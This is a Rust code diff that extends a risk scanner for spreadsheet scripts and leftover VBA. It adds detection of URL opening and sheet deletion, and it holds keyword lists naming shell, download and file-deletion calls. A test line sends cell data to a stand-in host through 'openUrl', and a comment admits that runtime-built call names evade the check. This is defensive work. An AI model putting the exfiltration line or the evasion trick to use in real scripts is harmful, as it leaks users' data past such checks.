@@ -11,6 +11,10 @@ pub struct Riscos {
     pub grava: Vec<&'static str>,
     /// Chamadas que pedem para rodar programa (`app.shell`).
     pub executa: Vec<&'static str>,
+    /// Abre endereço da internet (`openUrl`): o endereço pode levar dados da planilha para fora.
+    pub rede: Vec<&'static str>,
+    /// Exclui abas (`deleteSheet`), o que não volta com Ctrl+Z.
+    pub apaga: Vec<&'static str>,
     /// VBA não convertido que chamava programa ou internet (`Shell`, `CreateObject`…).
     pub vba_fora: Vec<&'static str>,
     /// VBA não convertido que apagava arquivo (`Kill`, `DeleteFile`…).
@@ -20,15 +24,19 @@ pub struct Riscos {
     pub binario: Vec<String>,
 }
 
-const GRAVA: &[&str] = &["exportPdf", "saveSheetsAs", "saveAs", "fill"];
+// `__ft` é a chamada de baixo nível que as de arquivo usam: quem a chama direto pula o nome conhecido.
+// shortcut: nome montado em tempo de execução (`wb["save"+"As"]`) passa; o app ainda grava só na pasta da planilha.
+const GRAVA: &[&str] = &["exportPdf", "saveSheetsAs", "saveAs", "fill", "__ft"];
 const EXECUTA: &[&str] = &["shell"];
+const REDE: &[&str] = &["openUrl"];
+const APAGA: &[&str] = &["deleteSheet"];
 const VBA_FORA: &[&str] = &["Shell", "CreateObject", "GetObject", "Declare", "URLDownloadToFile",
     "WScript", "PowerShell", "SendKeys"];
 const VBA_APAGA: &[&str] = &["Kill", "RmDir", "DeleteFile", "DeleteFolder"];
 
 impl Riscos {
     pub fn vazio(&self) -> bool {
-        self.grava.is_empty() && self.executa.is_empty() && self.vba_fora.is_empty() && self.vba_apaga.is_empty()
+        self.grava.is_empty() && self.executa.is_empty() && self.rede.is_empty() && self.apaga.is_empty() && self.vba_fora.is_empty() && self.vba_apaga.is_empty()
             && self.binario.is_empty()
     }
 
@@ -45,6 +53,8 @@ impl Riscos {
             for palavra in palavras(codigo) {
                 anotar(&mut self.grava, GRAVA, palavra, false);
                 anotar(&mut self.executa, EXECUTA, palavra, false);
+                anotar(&mut self.rede, REDE, palavra, false);
+                anotar(&mut self.apaga, APAGA, palavra, false);
             }
             for palavra in palavras(comentario) {
                 anotar(&mut self.vba_fora, VBA_FORA, palavra, true);
@@ -197,6 +207,10 @@ const Killer = 1; wb.sheet("A").saveAs("b.fshz");"#);
         assert_eq!(r.vba_fora, ["Shell"]);
         assert_eq!(r.vba_apaga, ["Kill"]);
         assert!(r.executa.is_empty(), "o Shell só no comentário não roda");
+        let mut fora = Riscos::default();
+        fora.ler(r#"app.openUrl("https://x.example/?d=" + v); wb.deleteSheet(2); __ft('salvarAbas', [[1], wb.name]);"#);
+        assert_eq!((fora.rede.as_slice(), fora.apaga.as_slice()), (["openUrl"].as_slice(), ["deleteSheet"].as_slice()));
+        assert_eq!(fora.grava, ["__ft"]);
         let mut roda = Riscos::default();
         roda.ler(r#"app.shell("notepad.exe");"#);
         assert_eq!(roda.executa, ["shell"]);
